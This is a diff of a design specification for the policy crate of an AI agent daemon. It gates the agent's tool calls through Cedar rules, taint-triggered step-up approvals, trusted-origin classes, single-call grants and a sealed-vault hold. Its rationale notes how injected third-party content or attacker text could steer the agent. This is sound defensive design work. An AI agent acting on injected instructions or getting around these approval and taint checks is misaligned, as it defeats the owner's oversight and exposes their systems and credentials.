@@ -30,8 +30,8 @@ edge for this).
 | `versions` | `PolicyVersionStore` trait + mem impl, `version_digest`, `reload` orchestration, sealed-vault fallback (§9) |
 
 Normal dependencies: `daromadar-types`, `cedar-policy` (default features only: `ipaddr`, `decimal`, `datetime`
-[research: deps Q4-cedar]), `arc-swap`, `serde`, `toml`, `sha2`, `url` (origin parsing for `[trust].origins` and
-`--trust`), `thiserror`, `async-trait`. No `tokio`, no `sqlx`, no `hmac` (MACs are computed behind the
+[research: deps Q4-cedar]), `arc-swap`, `serde`, `toml`, `sha2`, `url` (origin parsing for `[trust].origins`,
+`[trust].tool_origins` and `--trust`), `thiserror`, `async-trait`. No `tokio`, no `sqlx`, no `hmac` (MACs are computed behind the
 `ControlMacKey` trait, §9.5). Versions live only in spec 00. The crate root declares `#![forbid(unsafe_code)]`. All
 store traits use `#[async_trait]` (they are used as `Arc<dyn …>`). Shared types used here and owned elsewhere:
 `TaintSet` and its bit values (spec 00 §15.1), `daromadar_types::netblocks` (address-class table, content owned by
@@ -89,7 +89,8 @@ pub enum DenyReason {
     NoPermit,
     EvaluationError { count: usize },      // Cedar reported ≥ 1 evaluation error
     InvalidRequest { detail: String },     // entity/context construction or schema check failed
-    PolicyUnavailable,                     // no valid policy is active (§9.3)
+    PolicyUnavailable,                     // no valid policy is active (§9.3), or the sealed hold is set (§9.5);
+                                           // the audit record's detail says `sealed_hold` for the latter
 }
 pub enum BudgetKind { RunTokens, Turns, ConsecutiveToolErrors, UnknownUsage }
 
@@ -165,12 +166,12 @@ namespace Daromadar {
     run_tokens_reserved: Long,       // open reservations, §12.3
     turn_count: Long,
     consecutive_tool_errors: Long,
-    destination_trusted: Bool,       // §10.4 (incl. workspace_origins for source "workspace"); true when no new destination
+    destination_trusted: Bool,       // §10.4 (incl. [trust].origins and workspace_origins for source "workspace"); true when no new destination
     provider: String,                // ProviderId of the current turn; "" when there is none
     tool?: String,                   // MCP tool name; absent for egress_connect
     op?: String,                     // sub-operation, table §4.2
     http_method?: String,            // upper-case
-    origin?: String,                 // "https://host[:port]"
+    origin?: String,                 // "https://host[:port]" (IPv6 host bracketed)
     host?: String,                   // normalised host, §4.4
     port?: Long,
     ip?: ipaddr,                     // set at connect time, or when the host is an IP literal
@@ -273,7 +274,7 @@ pub struct RunPolicyState {
     pub trigger_origin: TriggerOrigin,
     pub taint: TaintSet,
     pub tainted_at_ms: Option<i64>,        // first moment taint became non-empty
-    pub trusted_origins: std::collections::BTreeSet<String>,   // §10.4 classes 1–4
+    pub trusted_origins: std::collections::BTreeSet<String>,   // §10.4 classes 1, 2, 4 (class 3/3w come from PolicyConfig)
     pub workspace_origins: std::collections::BTreeSet<String>, // §10.4 class 5: workspace egress only
 }
 impl RunPolicyState {
@@ -302,13 +303,13 @@ spec 16's binding encoding (`ToolRegistry::call_digest`, brief §6.1 step 2), ne
 | `http_request` GET/HEAD | `http_get` | `Origin::"<origin>"` | `http_method`, `origin`, `host`, `port`, `url_path`, `ip` if literal, `vault_handle`+`pin_match` if used |
 | `http_request` other methods | `http_mutate` | `Origin::"<origin>"` | same |
 | `browser_navigate` | `browser_read` | `Origin::"<target origin>"` | `op`=`navigate`, `origin`, `host`, `port`, `url_path` (opens a destination) |
-| `browser_back` | `browser_read` | `Origin::"<previous entry origin>"` | `op`=`back` (opens a destination unless the origin is the current one) |
+| `browser_back` | `browser_read` | `Origin::"<back_target origin>"` (spec 06 §14.3 `PlaywrightBridge::back_target`; a call with no known target is refused by spec 16 before evaluation) | `op`=`back`, `origin`, `host`, `port` (opens a destination unless the origin equals the current top origin; the handler withholds the result when the landed origin differs, spec 16 §9.4) |
 | `browser_snapshot`, `browser_screenshot`, `browser_wait_for`, `browser_tabs` | `browser_read` | `Origin::"<current tab origin>"` | `op`, `origin`, `host` (opens no destination; `browser_tabs select` opens the selected tab's origin only if it is not yet loaded) |
 | `browser_click`, `browser_type`, `browser_select_option`, `browser_press_key` | `browser_interact` | `Origin::"<target frame origin>"` | `op`, `origin`, `host`, `port` |
 | `browser_fill_secret` | `browser_secret_fill` | `VaultHandle::"<handle>"` | `origin`/`host`/`port` of the target frame, `vault_handle`, `pin_match` |
 | `workspace_exec` | `workspace_exec` | `Binary::"sh"` | `binary` = `"sh"` |
-| `workspace_read_file`, `workspace_list_dir`, `workspace_glob`, `workspace_grep` | `workspace_read` | `Path::"<path>"` | `path`, `op` |
-| `workspace_write_file`, `workspace_edit_file` | `workspace_write` | `Path::"<path>"` | `path`, `op` |
+| `workspace_read_file`, `workspace_list_dir`, `workspace_glob`, `workspace_grep` | `workspace_read` | `Path::"<path>"` | `path` = the tool's normalised base `path` argument, `op` = `read_file`/`list_dir`/`glob`/`grep` |
+| `workspace_write_file`, `workspace_edit_file` | `workspace_write` | `Path::"<path>"` | `path`, `op` = `write_file`/`edit_file` |
 | `schedule_create`, `schedule_cancel` | `schedule_manage` | `Schedule::"<id>"` or `Schedule::"new"` | `op` = `create`/`cancel` |
 | `schedule_list` | `schedule_read` | `Workspace::"<ws>"` | — |
 | `ask_user`, `notify_user` | `interact` | `Workspace::"<ws>"` | `op` = `ask`/`notify` |
@@ -318,6 +319,18 @@ spec 16's binding encoding (`ToolRegistry::call_digest`, brief §6.1 step 2), ne
 
 Pages that are `about:blank` or have an opaque origin use `Origin::"null"` with `scheme = "about"`, `host = ""`,
 `port = 0`.
+
+`Origin::"null"` is never grantable. For a call whose resource or frame origin is `null`, AllowForRun and
+AlwaysAllowScoped are NOT offered (AllowOnce, i.e. `CallDigest`, and Deny only). §11.2 rule 7 never matches an
+`Origin` or `HandleAtOrigin` constraint whose origin is `null`. `policy.toml [trust].origins` and `--trust` reject
+`null` at load and parse. `destination_trusted` is never true by membership for `null` (only by opening no
+destination).
+
+**Probe:** P-BROWSER-BACK-1 (live Playwright MCP, pinned version): (1) the `browser_navigate_back` result text
+includes the post-navigation page URL, which spec 16's landed-origin check parses; (2) a daemon `browser_evaluate` on
+the top document reports `document.activeElement.tagName == 'IFRAME'` with `contentDocument == null` when focus is
+inside a cross-origin iframe, so `focused_frame_origin` returns None rather than throwing; (3) a `browser_click` with
+an `f<N>e<M>` ref taken before that subframe navigated to another origin fails as a stale ref.
 
 `workspace_exec` takes one `command` string that always runs as `/bin/sh -c <command>` (spec 16 §5.4.18, §9.5). The
 binary is therefore always the interpreter: resource `Binary::"sh"`, `context.binary = "sh"`, and grants use
@@ -348,8 +361,8 @@ commands (§6.2).
 | value | rule |
 |---|---|
 | host | lower-case; IDNA to ASCII (punycode); strip one trailing dot; IPv6 literals without brackets; IPv4-mapped IPv6 converted to IPv4 |
-| origin | `scheme://host[:port]`, scheme `http`/`https` only, default port (80/443) omitted; tijori canonical pins always carry an explicit port (spec 04 §10.1, e.g. `https://api.example.com:443`), so origins are compared with tijori only through `tijori_core::match_origin` / `Vault::pin_check`, never by string equality |
-| CONNECT target | `host:443` → `https://host`; `host:p` → `https://host:p` |
+| origin | `scheme://host[:port]`, scheme `http`/`https` only, default port (80/443) omitted; tijori canonical pins always carry an explicit port (spec 04 §10.1, e.g. `https://api.example.com:443`), so origins are compared with tijori only through `tijori_core::match_origin` / `Vault::pin_check`, never by string equality; an IPv6 host is written in brackets (`https://[2001:db8::1]:8443`, the `url` crate serialisation, as in spec 04 §10.1), while the `host` fact and `Origin.host` attribute stay unbracketed |
+| CONNECT target | `host:443` → `https://host`; `host:p` → `https://host:p`; `[v6]:443` → `https://[v6]`; `[v6]:p` → `https://[v6]:p` |
 | method | upper-case ASCII token |
 | url_path | percent-decoding NOT applied; query and fragment removed; truncated to 2,048 chars |
 | path | absolute, `.`/`..` resolved lexically, no trailing `/` except root, must start with the container workspace root (spec 06); otherwise `InvalidRequest` |
@@ -361,7 +374,8 @@ commands (§6.2).
 
 ### 5.1 Steps (brief §8, normative)
 
-1. **Policy availability.** If the engine state is `Unavailable` → `Deny(PolicyUnavailable)`.
+1. **Policy availability.** If the engine state is `Unavailable` → `Deny(PolicyUnavailable)`. If the sealed hold is
+   set (§9.5) → `Deny(PolicyUnavailable)` with detail `sealed_hold` (never Allow).
 2. **Hard budget.** If any hard limit is reached (§12.2: run tokens used, turns, consecutive tool errors,
    unknown-usage turns) → `Deny(HardBudget)`. Grants are not consulted. The audit integrity hold (resolution B6,
    spec 08 §6.4) is not a step of this algorithm: spec 12 §6.2 step 4c and §7.5 step 0 refuse `Effect` calls during
@@ -378,7 +392,7 @@ commands (§6.2).
    to the decision" [research: deps Q4-cedar]). For each: read `@id` and `@ask` with
    `PolicySet::annotation(&policy_id, key)` (do not rely on `@id` replacing the `PolicyId`
    [research: deps Q4-cedar]). Each permit with `@ask` raises `RuleAsk{rule_id}` with the `@ask` text. Then add:
-   - `TaintStepUp` if `needs_step_up(action, binding, run)` (§10.3);
+   - `TaintStepUp` if `needs_step_up(action, binding, run, &snapshot.config.trust)` (§10.3);
    - `SoftBudget{threshold}` if a soft threshold is crossed and not yet discharged (§12.2).
    Obligations are deduplicated by `ObligationKind` and sorted.
 5. **Grants.** For each obligation, find a grant that matches it (§11.2). A matched grant discharges exactly that one
@@ -408,12 +422,17 @@ impl PolicyEngine {
     pub fn activate(&self, snap: PolicySnapshot);
     pub fn mark_unavailable(&self, error: &PolicyLoadError);
     pub fn current(&self) -> Arc<PolicyState>;
+    /// Sealed hold (§9.5): set while the vault is sealed and the owner's compiled files differ from the active
+    /// built-in snapshot (or from the active snapshot after a sealed `reload`); cleared by a successful reload.
+    pub fn sealed_hold(&self) -> bool;
+    pub fn set_sealed_hold(&self, on: bool);
 }
 
 impl PolicyEngine {
     pub fn evaluate(&self, inp: &EvalInput<'_>) -> Evaluation {
         let state = self.state.load();                                    // Arc<PolicyState>
         let PolicyState::Active(snap) = &**state else { return deny(PolicyUnavailable) };
+        if self.sealed_hold() { return deny_detail(PolicyUnavailable, "sealed_hold") }       // §9.5
         if let Some(b) = snap.config.budgets.hard_exceeded(inp.budget) {  // §12.2
             return deny(HardBudget(b));
         }
@@ -434,7 +453,7 @@ impl PolicyEngine {
                 raised.insert(Obligation::rule_ask(snap.rule_id(pid), text));
             }
         }
-        if taint::needs_step_up(inp.request.action, &inp.request.binding, inp.run) {
+        if taint::needs_step_up(inp.request.action, &inp.request.binding, inp.run, &snap.config.trust) {
             raised.insert(Obligation::taint_step_up());
         }
         if let Some(t) = snap.config.budgets.soft_crossed(inp.budget) { raised.insert(Obligation::soft(t)); }
@@ -451,9 +470,22 @@ impl PolicyEngine {
 }
 ```
 
-`EvalInput { request, run, budget, grants, now_ms }` (the shape spec 06 §6.6 and spec 12 §6.2 step 5 build); the
-caller loads candidate grants with `GrantStore::candidates` (§11.5) just before evaluation. `EvalInput` has no
-audit-hold field. `evaluate` is synchronous and deterministic for equal inputs (no clock read: `now_ms` is passed
+```rust
+pub struct EvalInput<'a> {
+    pub request: &'a PolicyRequest,
+    pub run: &'a RunPolicyState,
+    pub budget: &'a BudgetView,
+    pub grants: &'a [Grant],
+    pub now_ms: i64,
+    /// true only when the input is built by §13.4 (spec 12 §7.5 step 3); the dispatcher's ordinary evaluation
+    /// (spec 12 §6.2 step 5), egress evaluation (spec 06 §6.6) and the budget checks pass false.
+    pub execution_recheck: bool,
+}
+```
+
+This is the shape spec 06 §6.6 and spec 12 §6.2 step 5 build. The caller loads candidate grants with
+`GrantStore::candidates` (§11.5) just before evaluation. Only `execution_recheck = true` lets a once grant discharge
+an obligation (§11.2 rule 5). `EvalInput` has no audit-hold field. `evaluate` is synchronous and deterministic for equal inputs (no clock read: `now_ms` is passed
 in).
 
 ### 5.3 Truth table
@@ -481,6 +513,8 @@ threshold crossed; grant columns name the obligations a valid grant covers.
 | 16 | ok | allow | A | no | no | RuleAsk a for another origin / revoked / expired / other run | Ask[RuleAsk a] |
 | 17 | ok | allow | A | no | no | AllowOnce grant, digest differs | Ask[RuleAsk a] |
 | 18 | ok | allow | P + A, and `A` overridden by rule O (§6.5) | no | no | — | Allow (A not satisfied) |
+| 19 | ok | allow | A | no | no | AllowOnce grant, same digest, different `call_id` | Ask[RuleAsk a] |
+| 20 | ok | allow | A | no | no | AllowOnce grant for this `call_id`, `execution_recheck = false` | Ask[RuleAsk a] |
 
 ## 6. `policy.toml`
 
@@ -496,13 +530,15 @@ cedar_files = []                 # extra raw Cedar files, relative to <config di
 [preset_options]
 disable = []                     # preset rule ids to drop entirely (never guardrails)
 
-[trust]                          # exact origins added to every run's trusted host set (§10.4 class 3)
+[trust]
+# [trust].origins: exact origins trusted for WORKSPACE-container egress only (egress_connect, source = workspace; §10.4 class 3w). Never trusted for http_get / browser_read / browser_navigate.
 origins = [                      # default when the key is omitted: the package registries below; editable, [] = none
   "https://pypi.org", "https://files.pythonhosted.org", "https://registry.npmjs.org",
   "https://crates.io", "https://static.crates.io", "https://index.crates.io",
   "https://github.com", "https://codeload.github.com", "https://objects.githubusercontent.com",
   "https://proxy.golang.org", "https://sum.golang.org",
 ]
+tool_origins = []  # exact origins added to every run's trusted host set for tool-level destinations (§10.4 class 3); default empty. Do not list origins whose content third parties control (code forges, package registries).
 
 [guardrails]
 blocked_domains = []             # added to the built-in blocked hosts (§7.1); patterns as in §6.3
@@ -522,6 +558,11 @@ max_unknown_usage_turns = 2
 
 [[rules]]                        # zero or more, §6.2
 ```
+
+`tool_origins` is normalised like `origins` (§4.4; `TrustOrigin` error otherwise) and is covered by the policy hash
+and the canonical encoding of `PolicyConfig` (§8.4). `policy check` and activation emit the non-fatal warning
+`TRUST_SHARED_HOST` for any `tool_origins` entry that also appears in the built-in registry default list of
+`origins` above (these hosts serve third-party content that can carry an injection).
 
 ### 6.2 Rule schema
 
@@ -562,11 +603,16 @@ policy version record, never an error) for every `binaries` entry other than `"s
 matches every `workspace_exec` call. Owners who want to stop a command family use the container and egress boundary
 (spec 06) or an `ask`/`forbid` on `workspace_exec` as a whole.
 
+`paths` rules bind only the `workspace_*` file tools. `workspace_exec` can read and write any path in the container,
+so the compiler attaches the load warning `PathsNotExclusive{rule}` (non-fatal, like `BinariesNeverMatch`) to every
+forbid or ask rule with `paths`, unless `workspace_exec` is itself forbidden or asked.
+
 ### 6.3 Pattern syntax
 
 - Domain: `example.com` (exact host) or `*.example.com` (any strict subdomain; does not match `example.com`).
   Labels `[a-z0-9-]`, punycode allowed, `*` only as the whole leftmost label, at least two labels after `*.`.
-- Path: exact absolute path, or `<dir>/**` (everything below `<dir>`). No other globs.
+- Path: exact absolute path, or `<dir>/**` (`<dir>` itself and everything below it; the same set as a
+  `PathPrefix{dir}` grant, §11.2). No other globs.
 - Handle: exact handle (brief §4 regex) or `vault://<ns>/*`.
 - Method: `^[A-Z]{1,16}$`.
 
@@ -582,15 +628,23 @@ and `forbid` rules carry `@reason(reason)` when a reason is given.
 | `domains = ["x.com", "*.y.com"]` | `(context has host && (context.host == "x.com" \|\| context.host like "*.y.com"))` |
 | `methods = ["POST","PUT"]` | `(context has http_method && ["POST","PUT"].contains(context.http_method))` |
 | `binaries = ["git"]` | `(context has binary && ["git"].contains(context.binary))` |
-| `paths = ["/w/a", "/w/d/**"]` | `(context has path && (context.path == "/w/a" \|\| context.path like "/w/d/*"))` |
+| `paths = ["/w/a", "/w/d/**"]` | `(context has path && (context.path == "/w/a" \|\| context.path == "/w/d" \|\| context.path like "/w/d/*" \|\| <ancestor term>))` |
 | `handles = ["vault://gh/*"]` | `(context has vault_handle && context.vault_handle like "vault://gh/*")` |
 | `triggers = ["scheduled"]` | `["scheduled"].contains(context.trigger_origin)` |
 | `sources = ["workspace"]` | `(context has source && ["workspace"].contains(context.source))` |
 | `tainted = true` / `false` | `context.tainted` / `!context.tainted` |
 | `destination_trusted = …` | `context.destination_trusted` / `!context.destination_trusted` |
 
+Ancestor term (forbid and ask rules on `workspace_read` only): for each path entry P (exact or `<dir>/**`), the
+compiler lists every proper ancestor A of P from `/workspace` down to P's parent. It adds `(context has op &&
+["list_dir","glob","grep"].contains(context.op) && [A…].contains(context.path))`. So a recursive read whose base is
+at or above a protected path gets the rule's effect. Allow rules never get the ancestor term: a permit on a subtree
+does not permit a recursive read of its parent. Write ops (`write_file`, `edit_file`) never satisfy the ancestor
+term, so a rule that also lists `workspace_write` keeps the exact match for writes.
+
 All condition terms are joined with `&&` inside one `when { … }`; a rule without conditions has no `when`. String
-literals are escaped (`\` → `\\`, `"` → `\"`); the pattern validators already exclude `*` inside literal parts, so
+literals are escaped (`\` → `\\`, `"` → `\"`, newline → `\n`, CR → `\r`, tab → `\t`, NUL → `\0`, any other control
+character → `\u{XXXX}`); the pattern validators already exclude `*` inside literal parts, so
 `like` patterns contain only intended wildcards. Output order is deterministic: guardrails, then preset rules in
 table order, then `[[rules]]` in file order, then raw Cedar files in `cedar_files` order.
 
@@ -854,7 +908,8 @@ when { (context has source && ["provider"].contains(context.source))
 
 With taint step-up (§10.3) this gives the brief's balanced behaviour: reads and in-sandbox exec are allowed; after the
 run reads untrusted content, exec, mutations, interactions, secret fills, schedule changes, GETs/navigation to
-destinations outside the trusted host set, and workspace connections to destinations outside the trusted host set
+destinations outside the trusted host set (the registry defaults of `[trust].origins` are not part of it for these),
+and workspace connections to destinations outside the trusted host set
 and the run's workspace origins (§10.4 class 5) ask.
 
 ### 7.3 `strict`
@@ -1075,7 +1130,8 @@ pub async fn reload(engine: &PolicyEngine, store: &dyn PolicyVersionStore, src: 
 Triggers and their `source`: `daromadar policy reload` (CLI → local API, `cli`), the console's reload button
 (`console`), `POST /api/v1/policy/reload` (`api`), and SIGHUP to `daromadar serve` (`sighup`); spec 09 owns the
 commands and endpoints. The successful boot load (§9.3) runs steps 2–3 with `source = startup`; when the vault is
-sealed at boot, that activation is deferred to the unseal (§9.5) and still uses `source = startup`. There is no file
+sealed at boot, that activation is deferred to the unseal (§9.5) (and the sealed hold of §9.5 applies) and still
+uses `source = startup`. There is no file
 watcher in v1. File reading is done by `daromadar-daemon`; the policy crate receives text.
 
 The CLI and API surface is owned by spec 09; the commands that rely on this crate are listed in §9.4.
@@ -1089,13 +1145,14 @@ The CLI and API surface is owned by spec 09; the commands that rely on this crat
 - A failed hot reload leaves the previous snapshot active and reports the error; nothing is half-applied.
 - A schema parse failure (a build defect) makes `PolicyEngine::new` fail and the daemon refuses to start.
 - A sealed vault never loosens a load error: if the files fail to compile, the engine is `Unavailable` whether or not
-  the vault is sealed. The built-in fallback of §9.5 applies only to files that compile.
+  the vault is sealed. The built-in fallback of §9.5 applies only to files that compile, and runs proceed on it only
+  when the files compile to the built-in's hash; otherwise the sealed hold parks runs until unseal (§9.5).
 
 ### 9.4 Commands and endpoints that use this crate (syntax owned by spec 09)
 
 | command (spec 09 §9.3.3) | what it calls here |
 |---|---|
-| `daromadar policy check --file <path>` (offline) | `compile` + `load`, no activation; prints load errors, warnings (e.g. `BinariesNeverMatch`) or the hash |
+| `daromadar policy check --file <path>` (offline) | `compile` + `load`, no activation; prints load errors, warnings (e.g. `BinariesNeverMatch`, `PathsNotExclusive`, `TRUST_SHARED_HOST`) or the hash |
 | `daromadar policy check <tool> --args …` | `evaluate` against the active snapshot with a synthetic run; prints the full `Evaluation` |
 | `daromadar policy show --compiled` | prints the active `cedar_text` |
 | `daromadar policy reload [--dry-run] [--yes]` (also `config reload` and SIGHUP) | §9.2; refused with `VaultSealed` while sealed (§9.5) |
@@ -1144,9 +1201,9 @@ Use rules:
 | situation | grants | policy |
 |---|---|---|
 | vault unsealed | `insert` writes `control_mac`; `candidates()` returns only rows with `MacStatus::Valid` | `record_and_activate` writes `control_mac` |
-| vault sealed | `insert` fails with `StoreError::KeyUnavailable` (spec 12/13: an approval cannot be decided while sealed); `candidates()` returns no grants, so every obligation stays and the call is `Ask` (fallback, never Allow); `revoke` still works (it only removes authority) | the active snapshot is the last version activated (and MAC-written) in this boot; if none, `builtin_balanced(extra_blocked_cidrs)` (§8.2) is activated and recorded with `builtin = true`, `control_mac` NULL, `source = startup`; `reload` returns `VaultSealed` |
+| vault sealed | `insert` fails with `StoreError::KeyUnavailable` (spec 12/13: an approval cannot be decided while sealed); `candidates()` returns no grants, so every obligation stays and the call is `Ask` (fallback, never Allow); `revoke` still works (it only removes authority) | the active snapshot is the last version activated (and MAC-written) in this boot; if none, `builtin_balanced(extra_blocked_cidrs)` (§8.2) is activated and recorded with `builtin = true`, `control_mac` NULL, `source = startup`; the daemon has already compiled `policy.toml` + `cedar_files` (§9.3; a compile error → `Unavailable`). If the compiled file bundle's `PolicyHash` (§8.4) differs from the built-in bundle's, the engine sets the sealed hold (`PolicyEngine::sealed_hold() -> bool`). The built-in is never allowed to stand in for a different owner file, because it could be looser (owner forbid/ask rules, `blocked_domains`, `[budgets]`, a trimmed `[trust].origins`). While the hold is set, spec 12 starts no turn (the run parks `waiting_unseal`, `unseal:{n}`) and `evaluate` returns `Deny(PolicyUnavailable)` with detail `sealed_hold`, never Allow. The hold is not recorded and the built-in row stays the recorded active version. `reload` returns `VaultSealed` and records nothing; if the newly compiled bundle's hash differs from the active snapshot's, it also sets the sealed hold (a tightening edit made while sealed is never silently ignored) |
 | row MAC `Invalid` or `Missing` (not built-in) | never a candidate; the store reports `StoreError::Corrupt { grant_id }` on its warning channel and records spec 08's `control.mac_invalid` | `policy explain` prints the stored text marked "unverified"; nothing is activated from it (the evaluator never reads stored text, §9.1) |
-| unseal | — | if the active snapshot is the built-in one, the daemon reads and compiles the files again and calls `reload(…, source = Startup)`; a compile error makes the engine `Unavailable` (§9.3). Otherwise nothing changes |
+| unseal | — | if the active snapshot is the built-in one, the daemon reads and compiles the files again and calls `reload(…, source = Startup)`; a compile error makes the engine `Unavailable` (§9.3). Otherwise nothing changes. A successful reload clears the sealed hold; a compile error leaves the engine `Unavailable` |
 
 A NULL-MAC `policy_versions` row is accepted as the built-in bundle only when its `policy_hash` and `cedar_text`
 equal those of `builtin_balanced` compiled in this process; `policy explain` labels it "built-in (vault sealed)".
@@ -1155,7 +1212,8 @@ equal those of `builtin_balanced` compiled in this process; `policy explain` lab
 rotate_host_root: true, .. })` (spec 04 §4.6, §19 item 12). Without a re-sign step every control row would verify
 `Invalid` afterwards: permanent grants would stop discharging, every schedule tick and skill run would fail its
 `verify:{k}` step, and each row would raise `control.mac_invalid`. The daemon therefore runs every rotation it
-performs (the same path spec 08 §7.2 uses for the checkpoint key) as follows:
+performs (the only entry point is spec 09 `VaultService::rekey`: `daromadar vault rekey`, `POST
+/api/v1/vault/rekey`; the same path spec 08 §7.2 uses for the checkpoint key) as follows:
 
 1. It always includes `HostKeyLabel::parse("daromadar.control-mac/v1")` in `RekeyOptions.export_previous` (beside
    spec 08's checkpoint label), so `RekeyReport.previous_subkeys` returns the old `K_ctl`.
@@ -1184,7 +1242,7 @@ confirmed rotation every control row of a vault that daromadar uses is `Invalid`
 
 Residual risk (spec 14 R-07): the MAC covers only immutable columns, so a database writer can un-revoke a grant or
 reset a consumed once-grant. Both changes contradict the audit chain (`grant.revoked`, `grant.consumed`), and a reset
-once-grant still matches only its exact `call_digest`.
+once-grant still matches only its exact `call_digest` and `once_call_id`, and only in that call's §13.4 re-check.
 
 ## 10. Taint model
 
@@ -1235,16 +1293,17 @@ is not released (the call ends `failed`).
 ### 10.3 Step-up set
 
 ```rust
-pub fn needs_step_up(action: PolicyAction, b: &ResourceBinding, run: &RunPolicyState) -> bool {
+/// `trust` is the active snapshot's `PolicyConfig.trust` (classes 3 and 3w, §10.4); `destination_trusted` reads it.
+pub fn needs_step_up(action: PolicyAction, b: &ResourceBinding, run: &RunPolicyState, trust: &TrustConfig) -> bool {
     if run.taint.is_empty() { return false; }
     use PolicyAction::*;
     match action {
         HttpMutate | WorkspaceExec | BrowserInteract | BrowserSecretFill | ScheduleManage => true,
         #[cfg(feature = "dev-tools")]
         DevEffect => true,
-        HttpGet | BrowserRead => b.uses_vault_handle() || (b.opens_destination() && !destination_trusted(b, run)),
+        HttpGet | BrowserRead => b.uses_vault_handle() || (b.opens_destination() && !destination_trusted(b, run, trust)),
         EgressConnect => matches!(b, ResourceBinding::Connection { source: ConnSource::Workspace, .. })
-                         && !destination_trusted(b, run),
+                         && !destination_trusted(b, run, trust),
         _ => false,
     }
 }
@@ -1254,7 +1313,8 @@ Differences from the brief's list, decided here: `schedule_manage` is in the set
 attacker text into a future owner-authority instruction); a tainted `http_get` that injects a credential steps up
 even to a trusted destination; `egress_connect` from the browser container is not stepped up (§14.3; brief §8's
 "proxy CONNECT" is read as workspace-container connections, resolution B12); a workspace connection to one of the
-run's `workspace_origins` is not stepped up (§10.4 class 5, resolution B11).
+run's `workspace_origins` or to a `[trust].origins` entry is not stepped up (§10.4 classes 5 and 3w, resolution
+B11), while those registry origins never make a tool-level GET or navigation trusted.
 
 ### 10.4 Trusted host set and `destination_trusted`
 
@@ -1263,7 +1323,7 @@ A run's trusted host set (exact normalised origins) is the union of:
 1. origins the owner named for the task: `trusted_origins` given explicitly on `daromadar ask --trust <origin>` /
    the API, plus every `http://` or `https://` URL in the owner's task text (bare domain names are not extracted);
 2. origins of the run's skill's declared domains (spec 12; `example.com` → `https://example.com`);
-3. `policy.toml [trust].origins`;
+3. `policy.toml [trust].tool_origins`;
 4. origins of model-directed requests (`http_request` URLs, `browser_navigate`/`browser_back` targets, workspace
    egress connections) whose own call completed WITHOUT adding taint, while the run was untainted. Concretely: the
    dispatcher (or `before_first_byte` for a connection) commits the call's taint and the origin in ONE transaction,
@@ -1273,9 +1333,10 @@ A run's trusted host set (exact normalised origins) is the union of:
    step-up (spec 14 SEC-INJ-02). Browser sub-resource connections are never added.
 
 With the v1 taint sources (§10.1) every `http_request` result, every browser read result and every workspace
-connection adds taint, so class 4 is empty in practice and the set consists of the owner-named, skill and `[trust]`
-origins (classes 1–3). Class 4 is kept for a future tool that contacts an origin without releasing its content to the
-run; such an origin is trusted only because none of its bytes reached the run.
+connection adds taint, so class 4 is empty in practice and the set consists of classes 1–3 (class 3 =
+`[trust].tool_origins`, empty by default): the owner-named and skill origins plus any `tool_origins`. Class 4 is
+kept for a future tool that contacts an origin without releasing its content to the run; such an origin is trusted
+only because none of its bytes reached the run.
 
 Class 5, workspace origins (resolution B11). A separate per-run set `workspace_origins`, consulted ONLY for
 `egress_connect` with `source = workspace`: the origin of the workspace connection whose `before_first_byte` commit
@@ -1289,8 +1350,15 @@ traffic without a card, and any other new host is stepped up. Class 5 never make
 `browser_navigate` destination trusted, so the first-origin injection of spec 14 SEC-INJ-02 stays closed for tool
 calls.
 
+Class 3w, registry origins (resolution B11). `policy.toml [trust].origins` is consulted ONLY for `egress_connect`
+with `source = workspace`, exactly like class 5. It never makes an `http_get`, `browser_read`, `browser_navigate` or
+`browser_back` destination trusted, because these origins host third-party content that can carry an injection
+(spec 14 decision 19's rationale applies). Classes 3 and 3w are read from the active `PolicyConfig` at evaluation time and
+are never copied into `runs.trusted_origins` or `runs.workspace_origins`.
+
 `destination_trusted` is true when the request opens no new destination (table §4.2), or its destination origin is
-in the trusted host set, or — for a `Connection` binding with `ConnSource::Workspace` only — in `workspace_origins`.
+in `trusted_origins` (classes 1, 2, 4) or `[trust].tool_origins` (class 3), or, for a `Connection` binding with
+`ConnSource::Workspace` only, in `[trust].origins` (class 3w) or `workspace_origins` (class 5).
 Both sets are stored on the run (spec 13 `daromadar.runs`: `trusted_origins` and `workspace_origins`, each with an
 only-grows trigger) and only grow; nothing is added under class 4 or 5 once taint is non-empty before the call's
 (or connection's) commit.
@@ -1320,7 +1388,11 @@ pub struct Grant {
     pub revoked_at_ms: Option<i64>,
     pub policy_hash_at_creation: PolicyHash,
 }
-pub enum GrantScope { Once { run_id: RunId }, Run { run_id: RunId }, Permanent }
+pub enum GrantScope {
+    Once { run_id: RunId, call_id: CallId },   // the call whose approval created it
+    Run { run_id: RunId },
+    Permanent,
+}
 pub enum GrantConstraint {
     CallDigest([u8; 32]),                                              // AllowOnce
     Origin { origin: String, methods: Option<BTreeSet<String>>, handle: Option<String> },
@@ -1330,7 +1402,7 @@ pub enum GrantConstraint {
     PathPrefix { dir: String },                                        // matches dir and everything below
     MemoryScope { scope: String },
     ScheduleOp { op: ScheduleOp },
-    AnyResource,                                                       // only actions whose resource is Workspace
+    AnyResource,                     // actions whose resource is Workspace; for a SoftBudget grant, any action (§11.3)
 }
 ```
 
@@ -1342,16 +1414,21 @@ Cedar text.
 A grant `g` discharges obligation `ob` for evaluation input `inp` iff all hold:
 
 1. `g.workspace_id == req.workspace_id` and `g.actor_id == req.actor_id`;
-2. `g.action == req.action`;
+2. `g.action == req.action` (skipped for `SoftBudget`, §11.3);
 3. `g.obligation == ob.kind` (for `RuleAsk`, equal `rule_id`);
 4. `g.revoked_at_ms.is_none()` and `g.expires_at_ms.map_or(true, |e| now_ms < e)`;
-5. scope: `Once{run_id}`/`Run{run_id}` → `run_id == req.run_id`; `Permanent` → always;
+5. scope: `Run{run_id}` → `run_id == req.run_id`; `Once{run_id, call_id}` → `run_id == req.run_id` AND
+   `req.call_id == Some(call_id)` AND `inp.execution_recheck`; `Permanent` → always. A once grant therefore never
+   discharges an obligation in an ordinary evaluation, and never for any call other than the one it was approved
+   for, even one with an identical `call_digest`;
 6. `g.uses_remaining != Some(0)`;
 7. constraint matches the binding: `CallDigest(d)` → `req.call_digest == Some(d)`; `Origin` → equal normalised
    origin, method in `methods` when `Some`, equal handle (`None` matches only calls without a handle);
-   `HandleAtOrigin` → equal handle and frame origin; `Binary` → equal name; `Path` → equal path; `PathPrefix` →
+   `HandleAtOrigin` → equal handle and frame origin; an `Origin`/`HandleAtOrigin` constraint with origin `null`
+   never matches; `Binary` → equal name; `Path` → equal path; `PathPrefix` →
    path equals `dir` or starts with `dir + "/"`; `MemoryScope` → equal scope; `ScheduleOp` → equal op;
